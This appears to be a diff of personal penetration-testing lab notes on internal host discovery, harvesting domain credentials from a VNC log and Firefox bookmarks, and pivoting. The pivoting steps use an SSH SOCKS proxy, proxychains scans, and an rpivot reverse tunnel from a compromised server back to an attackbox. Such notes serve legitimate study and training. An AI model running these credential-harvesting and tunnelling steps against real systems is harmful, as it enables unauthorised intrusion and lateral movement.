@@ -51,7 +51,7 @@ select * from moz_bookmarks;
 - ip a revealed one of the hosts present in the internal ip range
 - scanning -sn reveals 3 hosts: 192.168.98.2, 192.168.98.15, 192.168.98.30
 - scanning 192.168.98.30 reveals it is windows machine
-- scanning 192.168.98.2 reveals it is MOST LIKELY a domain controller since `SERVICE` shows `DOMAIN` on tcp port 53
+- scanning 192.168.98.2 reveals it is (assumption) a domain controller since `SERVICE` shows `DOMAIN` on tcp port 53
 - cat .vnc_log reveals the user: child\employee and pass: Doctor@963. so user `employee` is a `domain child`
 - `select * from moz_bookmarks` reveals username and password as `http://192.168.98.30/admin/index.php?user=child\john&pass=User1@#$%6` so username of domain child `john` has password `User1@#$%6`
 
@@ -66,5 +66,19 @@ linpeas
 - firefox enum (go to places.sqlite as found from the linpeas output in automated enum)
 - places.sqlite contains a bunch of info like firefox bookmarks etc
 
-### Pivoting
-
+### Pivoting and Reverse pivoting
+- we cannot access the windows machine `192.168.98.30` directly 
+- host -> privilege -> windows host : host -> SOCKS PROXY -> windows host
+```sh
+ssh -D <socks-port> privilege@192.168.80.10 -> This will connect us to privilege server
+netstat -ano | grep 9050 -> this confirms that our machine is listening on port 9050
+proxychains nc 192.168.98.30 
+proxychains nmap -sT 192.168.98.30
+proxychains nmap -sn 192.168.98.30
+```
+- for rpivot we need to ensure both machines (attackbox and the compromised ssh server in this case) have the same python version installed
+- in rpivot we will be the server and the target will be the client
+- wget rpivot.zip and get rpivot-master
+- on the attackbox `python2 server.py --server-port 9980 --server-ip 0.0.0.0 --proxy-ip 127.0.0.1 --proxy-port 9050`
+- on the ssh server `python client.py --server-ip 10.10.200.2 --server-port 9980`
+- proceed with the proxychains enum on the windows target `192.168.98.30`
